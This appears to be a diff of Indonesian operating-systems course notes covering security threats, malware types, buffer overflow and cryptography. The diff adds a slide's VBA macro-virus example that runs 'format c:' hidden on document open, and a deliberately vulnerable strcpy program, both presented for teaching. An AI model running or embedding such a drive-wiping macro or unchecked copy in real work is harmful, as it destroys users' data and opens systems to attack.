@@ -13,7 +13,7 @@
  "jembatan": "[[bab-14]] mengasumsikan identitas proses benar dan aturan aksesnya ditaati. Bagaimana kalau penyerang mencuri password, menyusup lewat bug program, atau menyadap jaringan? Proteksi adalah **mekanisme di dalam** sistem; keamanan menghadapi **ancaman dari luar** dan membutuhkan alat tambahan seperti kriptografi.",
  "bagian": [
   {
-   "judul": "Masalah keamanan: CIA dan jenis pelanggaran",
+   "judul": "Keamanan menjaga kerahasiaan, integritas, dan ketersediaan",
    "blok": [
     {
      "t": "box",
@@ -48,7 +48,7 @@
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 290\"><title>Segitiga CIA: confidentiality, integrity, availability</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><polygon class=\"isi-biru\" points=\"360,20 140,250 580,250\" fill-opacity=\".35\"/><rect class=\"isi-biru\" x=\"260\" y=\"6\" width=\"200\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"360.0\" y=\"28.0\" text-anchor=\"middle\">Confidentiality</text><text class=\"teks-redup teks-kecil\" x=\"360.0\" y=\"46.0\" text-anchor=\"middle\">hanya yang berhak membaca</text><rect class=\"isi-hijau\" x=\"40\" y=\"230\" width=\"200\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"140.0\" y=\"252.0\" text-anchor=\"middle\">Integrity</text><text class=\"teks-redup teks-kecil\" x=\"140.0\" y=\"270.0\" text-anchor=\"middle\">hanya yang berhak mengubah</text><rect class=\"isi-oranye\" x=\"480\" y=\"230\" width=\"200\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"580.0\" y=\"252.0\" text-anchor=\"middle\">Availability</text><text class=\"teks-redup teks-kecil\" x=\"580.0\" y=\"270.0\" text-anchor=\"middle\">ada saat dibutuhkan</text><text class=\"teks tebal\" x=\"360\" y=\"140\" text-anchor=\"middle\">CIA triad</text><text class=\"teks-redup teks-kecil\" x=\"360\" y=\"165\" text-anchor=\"middle\">tiga hal yang dijaga keamanan</text></svg>",
-     "caption": "Tiga sifat yang dijaga. Pertahanan khas: confidentiality → enkripsi, kontrol akses; integrity → hash, MAC, tanda tangan digital; availability → backup, RAID, perlindungan DoS."
+     "caption": "Tiga sifat yang dijaga. Pertahanan khas: confidentiality → enkripsi, kontrol akses; integrity → hash, MAC, tanda tangan digital; availability → backup, RAID, perlindungan DoS"
     },
     {
      "t": "tabel",
@@ -71,7 +71,7 @@
       [
        "Breach of availability",
        "Data/layanan dihancurkan atau tidak bisa diakses",
-       "Ransomware, menghapus database situs"
+       "Ransomware, menghapus database situs; diukur dengan uptime (persentase waktu sistem bisa dipakai)"
       ],
       [
        "Theft of service",
@@ -88,12 +88,12 @@
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 700 420\"><title>Empat jenis ancaman terhadap aliran informasi dan aspek CIA yang dilanggar</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><text class=\"teks tebal\" x=\"20\" y=\"30\" text-anchor=\"start\">Aliran normal</text><text class=\"teks-redup teks-kecil\" x=\"20\" y=\"48\" text-anchor=\"start\"></text><rect class=\"isi-biru\" x=\"260\" y=\"12\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"305.0\" y=\"37.0\" text-anchor=\"middle\">sumber</text><rect class=\"isi-biru\" x=\"580\" y=\"12\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"625.0\" y=\"37.0\" text-anchor=\"middle\">tujuan</text><line class=\"garis\" x1=\"350\" y1=\"32\" x2=\"578\" y2=\"32\" marker-end=\"url(#pn)\"/><text class=\"teks tebal\" x=\"20\" y=\"112\" text-anchor=\"start\">Interruption</text><text class=\"teks-oranye teks-kecil\" x=\"20\" y=\"130\" text-anchor=\"start\">→ availability</text><rect class=\"isi-biru\" x=\"260\" y=\"94\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"305.0\" y=\"119.0\" text-anchor=\"middle\">sumber</text><rect class=\"isi-biru\" x=\"580\" y=\"94\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"625.0\" y=\"119.0\" text-anchor=\"middle\">tujuan</text><line class=\"garis-merah\" x1=\"350\" y1=\"114\" x2=\"450\" y2=\"114\"/><text class=\"teks-merah tebal\" x=\"465\" y=\"120\" text-anchor=\"middle\">✕</text><text class=\"teks-merah teks-kecil\" x=\"520\" y=\"120\" text-anchor=\"middle\">terputus</text><text class=\"teks tebal\" x=\"20\" y=\"194\" text-anchor=\"start\">Interception</text><text class=\"teks-biru teks-kecil\" x=\"20\" y=\"212\" text-anchor=\"start\">→ confidentiality</text><rect class=\"isi-biru\" x=\"260\" y=\"176\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"305.0\" y=\"201.0\" text-anchor=\"middle\">sumber</text><rect class=\"isi-biru\" x=\"580\" y=\"176\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"625.0\" y=\"201.0\" text-anchor=\"middle\">tujuan</text><line class=\"garis\" x1=\"350\" y1=\"196\" x2=\"578\" y2=\"196\" marker-end=\"url(#pn)\"/><rect class=\"isi-merah\" x=\"420\" y=\"216\" width=\"90\" height=\"28\" rx=\"10\"/><text class=\"teks teks-kecil\" x=\"465.0\" y=\"235.0\" text-anchor=\"middle\">penyadap</text><line class=\"garis-merah\" x1=\"465\" y1=\"196\" x2=\"465\" y2=\"214\" marker-end=\"url(#pn)\"/><text class=\"teks tebal\" x=\"20\" y=\"276\" text-anchor=\"start\">Modification</text><text class=\"teks-hijau teks-kecil\" x=\"20\" y=\"294\" text-anchor=\"start\">→ integrity</text><rect class=\"isi-biru\" x=\"260\" y=\"258\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"305.0\" y=\"283.0\" text-anchor=\"middle\">sumber</text><rect class=\"isi-biru\" x=\"580\" y=\"258\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"625.0\" y=\"283.0\" text-anchor=\"middle\">tujuan</text><line class=\"garis\" x1=\"350\" y1=\"278\" x2=\"418\" y2=\"278\" marker-end=\"url(#pn)\"/><rect class=\"isi-merah\" x=\"420\" y=\"260\" width=\"90\" height=\"36\" rx=\"10\"/><text class=\"teks teks-kecil\" x=\"465.0\" y=\"283.0\" text-anchor=\"middle\">pengubah</text><line class=\"garis-merah\" x1=\"510\" y1=\"278\" x2=\"578\" y2=\"278\" marker-end=\"url(#pn)\"/><text class=\"teks tebal\" x=\"20\" y=\"358\" text-anchor=\"start\">Fabrication</text><text class=\"teks-hijau teks-kecil\" x=\"20\" y=\"376\" text-anchor=\"start\">→ integrity (keaslian)</text><rect class=\"isi-biru\" x=\"260\" y=\"340\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"305.0\" y=\"365.0\" text-anchor=\"middle\">sumber</text><rect class=\"isi-biru\" x=\"580\" y=\"340\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"625.0\" y=\"365.0\" text-anchor=\"middle\">tujuan</text><rect class=\"isi-merah\" x=\"420\" y=\"342\" width=\"90\" height=\"36\" rx=\"10\"/><text class=\"teks teks-kecil\" x=\"465.0\" y=\"365.0\" text-anchor=\"middle\">pemalsu</text><line class=\"garis-merah\" x1=\"510\" y1=\"360\" x2=\"578\" y2=\"360\" marker-end=\"url(#pn)\"/></svg>",
-     "caption": "Klasifikasi ancaman berdasarkan aliran informasi, yang dipakai di soal UAS 2020/21."
+     "caption": "Klasifikasi ancaman berdasarkan aliran informasi. Klasifikasi ini tidak ada di slide 2026, tetapi muncul di soal ujian lama dan membantu memetakan serangan ke aspek CIA"
     },
     {
      "t": "box",
      "jenis": "sering-keluar",
-     "x": "UAS 2020/21 (pilihan ganda): \"aset hanya dapat dimodifikasi oleh yang berhak\" → **integritas**. Interupsi → **ketersediaan**. Intersepsi → **kerahasiaan**. Fabrikasi → **integritas** (keaslian data). Menyalin software secara ilegal → **kerahasiaan** (salinan tidak sah dibuat). Ingat pola: dicegat = dibaca, diputus = hilang, diubah/dipalsukan = tidak bisa dipercaya."
+     "x": "UAS 2020/21 memuat beberapa soal pilihan ganda yang meminta aspek CIA mana yang dilanggar oleh suatu ancaman atau yang dijaga oleh suatu aturan. Ingat polanya: dicegat berarti dibaca (kerahasiaan), diputus berarti hilang (ketersediaan), diubah atau dipalsukan berarti tidak bisa dipercaya (integritas). Menyalin software secara ilegal termasuk pelanggaran kerahasiaan karena salinan tidak sah dibuat."
     },
     {
      "t": "list",
@@ -108,17 +108,17 @@
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 700 250\"><title>Serangan standar: masquerading dan man-in-the-middle</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><text class=\"teks tebal\" x=\"20\" y=\"42\" text-anchor=\"start\">Normal</text><rect class=\"isi-biru\" x=\"210\" y=\"20\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"260.0\" y=\"45.0\" text-anchor=\"middle\">pengirim</text><rect class=\"isi-biru\" x=\"580\" y=\"20\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"630.0\" y=\"45.0\" text-anchor=\"middle\">penerima</text><line class=\"garis\" x1=\"310\" y1=\"40\" x2=\"578\" y2=\"40\" marker-end=\"url(#pn)\"/><text class=\"teks tebal\" x=\"20\" y=\"120\" text-anchor=\"start\">Masquerading</text><rect class=\"isi-biru\" x=\"210\" y=\"98\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"260.0\" y=\"123.0\" text-anchor=\"middle\">pengirim</text><rect class=\"isi-biru\" x=\"580\" y=\"98\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"630.0\" y=\"123.0\" text-anchor=\"middle\">penerima</text><rect class=\"isi-merah\" x=\"395\" y=\"98\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"445.0\" y=\"123.0\" text-anchor=\"middle\">penyerang</text><line class=\"garis-merah\" x1=\"495\" y1=\"118\" x2=\"578\" y2=\"118\" marker-end=\"url(#pn)\"/><text class=\"teks-redup teks-kecil\" x=\"445\" y=\"154\" text-anchor=\"middle\">mengaku sebagai pengirim</text><text class=\"teks tebal\" x=\"20\" y=\"198\" text-anchor=\"start\">Man-in-the-middle</text><rect class=\"isi-biru\" x=\"210\" y=\"176\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"260.0\" y=\"201.0\" text-anchor=\"middle\">pengirim</text><rect class=\"isi-biru\" x=\"580\" y=\"176\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"630.0\" y=\"201.0\" text-anchor=\"middle\">penerima</text><rect class=\"isi-merah\" x=\"395\" y=\"176\" width=\"100\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"445.0\" y=\"201.0\" text-anchor=\"middle\">penyerang</text><line class=\"garis-merah\" x1=\"310\" y1=\"196\" x2=\"393\" y2=\"196\" marker-end=\"url(#pn)\"/><line class=\"garis-merah\" x1=\"495\" y1=\"196\" x2=\"578\" y2=\"196\" marker-end=\"url(#pn)\"/><text class=\"teks-redup teks-kecil\" x=\"445\" y=\"232\" text-anchor=\"middle\">di tengah, menyamar ke dua arah</text></svg>",
-     "caption": "Pada komunikasi normal penyerang tidak terlibat. Pada masquerading pengirim asli tidak terlibat. Pada MITM keduanya mengira berbicara langsung."
+     "caption": "Pada komunikasi normal penyerang tidak terlibat. Pada masquerading pengirim asli tidak terlibat. Pada MITM keduanya mengira berbicara langsung"
     },
     {
      "t": "diagram",
-     "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 222\"><title>Empat level keamanan; keamanan hanya sekuat mata rantai terlemah (termasuk manusia)</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"isi-biru\" x=\"20\" y=\"14\" width=\"680\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"40\" y=\"40\" text-anchor=\"start\">Aplikasi</text><text class=\"teks teks-kecil\" x=\"210\" y=\"40\" text-anchor=\"start\">bug logika, code injection → sandbox, code review</text><rect class=\"isi-hijau\" x=\"40\" y=\"64\" width=\"640\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"60\" y=\"90\" text-anchor=\"start\">Sistem operasi</text><text class=\"teks teks-kecil\" x=\"210\" y=\"90\" text-anchor=\"start\">default tidak aman → patch, hardening</text><rect class=\"isi-oranye\" x=\"60\" y=\"114\" width=\"600\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"80\" y=\"140\" text-anchor=\"start\">Jaringan</text><text class=\"teks teks-kecil\" x=\"210\" y=\"140\" text-anchor=\"start\">sniffing, spoofing → enkripsi, autentikasi, filter</text><rect class=\"isi-ungu\" x=\"80\" y=\"164\" width=\"560\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"100\" y=\"190\" text-anchor=\"start\">Fisik</text><text class=\"teks teks-kecil\" x=\"210\" y=\"190\" text-anchor=\"start\">akses ke konsol, serangan hardware → penjaga, enkripsi perangkat</text></svg>",
-     "caption": "Keamanan harus dijaga di empat level. Terlalu banyak kontrol juga merugikan: pengguna akan mengakalinya (menulis password di kertas, berbagi akun)."
+     "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 222\"><title>Empat level keamanan; keamanan hanya sekuat mata rantai terlemah (termasuk manusia)</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"kotak\" x=\"20\" y=\"14\" width=\"680\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"40\" y=\"40\" text-anchor=\"start\">Aplikasi</text><text class=\"teks teks-kecil\" x=\"210\" y=\"40\" text-anchor=\"start\">bug logika, code injection → sandbox, code review</text><rect class=\"isi-kuning\" x=\"40\" y=\"64\" width=\"640\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"60\" y=\"90\" text-anchor=\"start\">Sistem operasi</text><text class=\"teks teks-kecil\" x=\"210\" y=\"90\" text-anchor=\"start\">default tidak aman → patch, hardening</text><rect class=\"kotak\" x=\"60\" y=\"114\" width=\"600\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"80\" y=\"140\" text-anchor=\"start\">Jaringan</text><text class=\"teks teks-kecil\" x=\"210\" y=\"140\" text-anchor=\"start\">sniffing, spoofing → enkripsi, autentikasi, filter</text><rect class=\"kotak\" x=\"80\" y=\"164\" width=\"560\" height=\"42\" rx=\"6\"/><text class=\"teks tebal\" x=\"100\" y=\"190\" text-anchor=\"start\">Fisik</text><text class=\"teks teks-kecil\" x=\"210\" y=\"190\" text-anchor=\"start\">akses ke konsol, serangan hardware → penjaga, enkripsi perangkat</text></svg>",
+     "caption": "Keamanan harus dijaga di empat level, dan keamanan mutlak tidak mungkin; targetnya membuat biaya penyerang cukup tinggi. Keamanan hanya sekuat mata rantai terlemah, termasuk manusia lewat **phishing** (pesan atau situs palsu yang memancing kredensial) dan **social engineering** (memanipulasi orang, bukan mesin). Terlalu banyak kontrol juga merugikan: pengguna akan mengakalinya (menulis password di kertas, berbagi akun), dan kontrol yang terlalu ketat bisa mengunci pengguna sah, yang juga hilangnya availability"
     }
    ]
   },
   {
-   "judul": "Ancaman program, sistem, dan jaringan",
+   "judul": "Ancaman datang dari program jahat, bug, dan jaringan",
    "blok": [
     {
      "t": "tabel",
@@ -129,11 +129,15 @@
      "baris": [
       [
        "Trojan horse",
-       "Program yang tampak berguna tetapi menyalahgunakan hak pengguna yang menjalankannya; termasuk spyware"
+       "Program yang tampak berguna tetapi menyalahgunakan hak pengguna yang menjalankannya; termasuk spyware; termasuk spyware, iklan pop-up, dan *covert channel* (jalur tersembunyi yang membocorkan informasi lewat sesuatu yang bukan alat komunikasi); sampai 80% spam dikirim lewat sistem yang terinfeksi spyware"
       ],
       [
        "Trap door (backdoor)",
-       "ID/password rahasia yang melewati prosedur keamanan; bisa ditanam di compiler"
+       "ID/password rahasia yang melewati prosedur keamanan; bisa ditanam di compiler. Sulit dideteksi: code review bisa menemukannya di source, tetapi trap door di compiler menyisipkan dirinya lagi setiap kali source bersih dikompilasi (Ken Thompson, *Reflections on Trusting Trust*, 1984). Penangkalnya: build tools tepercaya, *reproducible build*, dan membandingkan hasil kompilasi dari compiler yang berbeda"
+      ],
+      [
+       "Remote Access Tool (RAT)",
+       "Ditinggalkan penyerang (sering lewat trojan) agar bisa mengendalikan mesin lagi nanti"
       ],
       [
        "Logic bomb",
@@ -153,7 +157,7 @@
       ],
       [
        "Worm",
-       "Program mandiri yang menyebar sendiri lewat jaringan (contoh: Morris worm 1988 lewat finger, sendmail, rsh)"
+       "Program mandiri yang menyebar sendiri lewat jaringan (contoh: Morris worm 1988 lewat finger, sendmail, rsh) (dikirim pertama dalam 99 baris C yang disebut *grappling hook*, lalu mengambil program worm utama). Worm Morris juga menebak password akun lain di sistem lokal; jika target sudah terinfeksi ia batal, kecuali setiap kali ke-7, sehingga host terinfeksi berulang-ulang"
       ],
       [
        "Port scanning",
@@ -161,7 +165,7 @@
       ],
       [
        "Denial of service / DDoS",
-       "Membebani target sampai tidak bisa bekerja; DDoS dari banyak mesin (botnet), misalnya SYN flood"
+       "Membebani target sampai tidak bisa bekerja; DDoS dari banyak mesin (botnet), misalnya SYN flood; fork bomb dari program yang salah juga bisa menyebabkan DoS"
       ]
      ]
     },
@@ -187,28 +191,133 @@
      }
     },
     {
+     "t": "kode",
+     "bahasa": "vb",
+     "x": "Sub AutoOpen()\n    Dim oFS\n    Set oFS = CreateObject(\"Scripting.FileSystemObject\")\n    vs = Shell(\"c:command.com /k format c:\", vbHide)\nEnd Sub",
+     "caption": "Contoh macro virus di slide: AutoOpen berjalan begitu dokumen dibuka, dan vbHide menyembunyikan jendela selama format c: menghapus drive"
+    },
+    {
+     "t": "tabel",
+     "kepala": [
+      "Kategori virus",
+      "Cara kerja"
+     ],
+     "baris": [
+      [
+       "File / parasitic",
+       "Menempel ke file dan mengubah awal program agar virus jalan duluan"
+      ],
+      [
+       "Boot / memory",
+       "Menulari boot sector, jalan sebelum OS, tinggal di memori"
+      ],
+      [
+       "Macro",
+       "Ditulis dalam bahasa macro; jalan saat dokumen dibuka"
+      ],
+      [
+       "Source code",
+       "Mencari file sumber dan menyisipkan dirinya"
+      ],
+      [
+       "Polymorphic",
+       "Mengubah kodenya setiap terpasang agar tidak punya signature tetap"
+      ],
+      [
+       "Encrypted",
+       "Badan virus terenkripsi plus rutin dekripsi kecil"
+      ],
+      [
+       "Stealth",
+       "Mengubah bagian sistem yang bisa mendeteksinya"
+      ],
+      [
+       "Tunneling",
+       "Memasang diri di rantai interrupt handler atau driver untuk menghindari pemindai"
+      ],
+      [
+       "Multipartite",
+       "Menulari beberapa bagian sekaligus: boot sector, memori, file"
+      ],
+      [
+       "Armored",
+       "Dikaburkan dan dikompresi agar sulit dianalisis dan dihapus"
+      ]
+     ],
+     "caption": "Virus dimasukkan ke sistem oleh *virus dropper*. Antivirus mencari signature (pola byte khas) virus yang dikenal"
+    },
+    {
+     "t": "kode",
+     "bahasa": "c",
+     "x": "#include <stdio.h>\n#include <string.h>\n#define BUFFER_SIZE 256\n\nint main(int argc, char *argv[]) {\n    char buffer[BUFFER_SIZE];\n    if (argc < 2)\n        return -1;\n    strcpy(buffer, argv[1]);\n    return 0;\n}",
+     "caption": "Program yang rentan buffer overflow: argv[1] sepenuhnya dikendalikan user, dan strcpy menyalin tanpa memeriksa panjang. Byte setelah buffer[255] menimpa apa pun di atasnya di stack, termasuk return address. Perbaikannya: `strncpy(buffer, argv[1], sizeof(buffer) - 1)`"
+    },
+    {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 300\"><title>Buffer overflow: input terlalu panjang menimpa return address sehingga fungsi kembali ke kode penyerang</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><text class=\"teks-redup teks-kecil\" x=\"150\" y=\"20\" text-anchor=\"middle\">stack frame (alamat naik ke bawah)</text><rect class=\"isi-biru\" x=\"40\" y=\"30\" width=\"220\" height=\"80\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"150\" y=\"75.0\" text-anchor=\"middle\">buffer[0..255]</text><rect class=\"kotak\" x=\"40\" y=\"114\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"150\" y=\"137.0\" text-anchor=\"middle\">saved frame pointer</text><rect class=\"isi-kuning\" x=\"40\" y=\"154\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"150\" y=\"177.0\" text-anchor=\"middle\">return address</text><rect class=\"kotak\" x=\"40\" y=\"194\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"150\" y=\"217.0\" text-anchor=\"middle\">…frame pemanggil</text><text class=\"teks-redup teks-kecil\" x=\"470\" y=\"20\" text-anchor=\"middle\">setelah strcpy(buffer, argv[1]) terlalu panjang</text><rect class=\"isi-merah\" x=\"360\" y=\"30\" width=\"220\" height=\"50\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"470\" y=\"60.0\" text-anchor=\"middle\">NOP NOP NOP … (sled)</text><rect class=\"isi-merah\" x=\"360\" y=\"84\" width=\"220\" height=\"30\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"470\" y=\"104.0\" text-anchor=\"middle\">shellcode</text><rect class=\"isi-merah\" x=\"360\" y=\"118\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"470\" y=\"141.0\" text-anchor=\"middle\">tertimpa</text><rect class=\"isi-merah\" x=\"360\" y=\"158\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"470\" y=\"181.0\" text-anchor=\"middle\">→ alamat ke sled</text><rect class=\"kotak\" x=\"360\" y=\"198\" width=\"220\" height=\"36\" rx=\"4\"/><text class=\"teks teks-kecil tebal\" x=\"470\" y=\"221.0\" text-anchor=\"middle\">…frame pemanggil</text><path class=\"garis-merah\" d=\"M580,180 C 640,180 640,60 582,55\" fill=\"none\" marker-end=\"url(#pn)\"/><text class=\"teks-merah teks-kecil\" x=\"650\" y=\"120\" text-anchor=\"start\">return</text><text class=\"teks-merah teks-kecil\" x=\"650\" y=\"136\" text-anchor=\"start\">lompat</text><line class=\"garis-oranye\" x1=\"150\" y1=\"230\" x2=\"150\" y2=\"250\" marker-end=\"url(#pn)\"/><text class=\"teks-oranye teks-kecil\" x=\"150\" y=\"268\" text-anchor=\"middle\">strcpy tidak cek batas →</text><text class=\"teks-oranye teks-kecil\" x=\"150\" y=\"284\" text-anchor=\"middle\">pakai strncpy, bahasa memory-safe</text><text class=\"teks-hijau teks-kecil\" x=\"470\" y=\"268\" text-anchor=\"middle\">Pertahanan: NX bit (stack tidak executable),</text><text class=\"teks-hijau teks-kecil\" x=\"470\" y=\"284\" text-anchor=\"middle\">tetapi masih ada return-oriented programming</text></svg>",
-     "caption": "Buffer overflow pada `strcpy(buffer, argv[1])`. Penyerang mengisi buffer dengan *NOP sled* dan *shellcode*, lalu menimpa return address agar fungsi kembali ke sled."
+     "caption": "Buffer overflow pada `strcpy(buffer, argv[1])`. Penyerang mengisi buffer dengan *NOP sled* dan *shellcode*, lalu menimpa return address agar fungsi kembali ke sled"
+    },
+    {
+     "t": "list",
+     "items": [
+      "**Code injection** terjadi karena kode sistem yang **tidak jahat tetapi bug** memungkinkan kode baru disisipkan atau diubah. Penyebabnya paradigma pemrograman yang tidak aman, terutama di C/C++ yang memberi akses memori langsung lewat pointer: tidak ada pengecekan batas array, pointer bisa menunjuk ke mana saja, dan data serta return address berbagi stack.",
+      "**Hasilnya** tergantung apa yang tertimpa: tidak ada yang penting (tidak ketahuan), variabel lain (logika program berubah), return address (crash/DoS), atau return address yang diarahkan ke kode penyerang lewat **trampoline**: return address mengarah kira-kira ke NOP sled, dan di mana pun mendarat, eksekusi meluncur ke shellcode.",
+      "**Butuh programmer hebat?** Untuk menemukan bug dan menulis exploit, ya. Untuk memakainya, tidak: *script kiddie* cukup menjalankan exploit buatan orang lain. Exploit bisa memberi shell dengan hak pemilik proses dan bisa dijalankan lewat jaringan melewati firewall."
+     ]
     },
     {
      "t": "box",
      "jenis": "catatan",
      "x": "**Boot-sector virus**: menyalin boot sector asli ke lokasi lain, menggantinya dengan dirinya, bersembunyi di memori saat boot, lalu menempel pada interrupt baca-tulis disk untuk menulari setiap disk baru. Kenapa Windows paling sering diserang: dulu semua orang administrator, dan *monoculture* (satu exploit mengenai jutaan mesin yang sama)."
+    },
+    {
+     "t": "list",
+     "items": [
+      "**Begitu tersambung ke Internet, batas fisik hilang.** Banyak sistem dibuat terbuka, bukan aman, secara default; mengecilkan *attack surface* (semua titik masuk seperti port, layanan, input) membuatnya lebih sulit dipakai dan dikelola.",
+      "Ancaman jaringan lebih sulit dideteksi dan dicegah: sistem proteksinya lebih lemah, sulit punya *shared secret* sebagai dasar akses, dan lokasi penyerang sulit diketahui karena yang terlihat hanya alamat IP.",
+      "**Port scanning**: percobaan otomatis menyambung ke banyak port di satu atau banyak alamat IP untuk mengenali layanan, protokol, OS, dan versinya. Alatnya misalnya nmap (memindai port) dan nessus (punya database bug dan exploit). Biasanya dijalankan dari mesin *zombie* agar jejaknya tidak kembali ke penyerang.",
+      "**SYN flood**: setiap SYN membuat entri setengah-terbuka di antrean backlog yang ukurannya tetap; SYN yang tidak pernah diselesaikan memenuhi antrean sehingga klien baru ditolak. *SYN cookies* menghindari penyimpanan state sampai handshake selesai. Dari volume saja sering sulit membedakan serangan dengan situs yang memang sedang ramai."
+     ]
     }
    ]
   },
   {
-   "judul": "Kriptografi sebagai alat keamanan",
+   "judul": "Kriptografi membatasi siapa yang bisa membaca dan mengirim",
    "blok": [
     {
      "t": "p",
-     "x": "Di dalam satu komputer, OS tahu persis proses mana yang mengirim pesan. Di jaringan tidak: alamat IP bisa dipalsukan. Kriptografi membatasi **siapa yang bisa menerima** (enkripsi) dan **siapa yang bisa mengirim** (autentikasi) memakai **kunci**, sementara algoritmanya sendiri dianggap publik."
+     "x": "Di dalam satu komputer, OS tahu persis proses mana yang mengirim pesan. Di jaringan tidak: alamat IP bisa dipalsukan. Kriptografi membatasi **siapa yang bisa menerima** (enkripsi) dan **siapa yang bisa mengirim** (autentikasi) memakai **kunci**, sementara algoritmanya sendiri dianggap publik. Secara formal, algoritma enkripsi terdiri dari himpunan kunci K, pesan M, dan ciphertext C, fungsi enkripsi $E_k$ dan dekripsi $D_k$. Sifat esensialnya: dari ciphertext c, komputer hanya bisa menemukan plaintext m dengan $E_k(m) = c$ jika memegang k. Karena ciphertext biasanya terekspos di jaringan, k harus mustahil diturunkan dari ciphertext. Dengan begitu pesan bisa dikirim aman lewat medium yang tidak aman."
     },
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 240\"><title>Enkripsi simetris memakai satu kunci rahasia; asimetris memakai pasangan kunci publik dan privat</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><text class=\"teks tebal\" x=\"20\" y=\"26\" text-anchor=\"start\">Simetris</text><rect class=\"isi-biru\" x=\"20\" y=\"40\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"65.0\" y=\"65.0\" text-anchor=\"middle\">m</text><rect class=\"isi-hijau\" x=\"150\" y=\"40\" width=\"110\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"205.0\" y=\"65.0\" text-anchor=\"middle\">E(k, m)</text><rect class=\"kotak\" x=\"300\" y=\"40\" width=\"120\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"360.0\" y=\"65.0\" text-anchor=\"middle\">c (di jaringan)</text><rect class=\"isi-hijau\" x=\"460\" y=\"40\" width=\"110\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"515.0\" 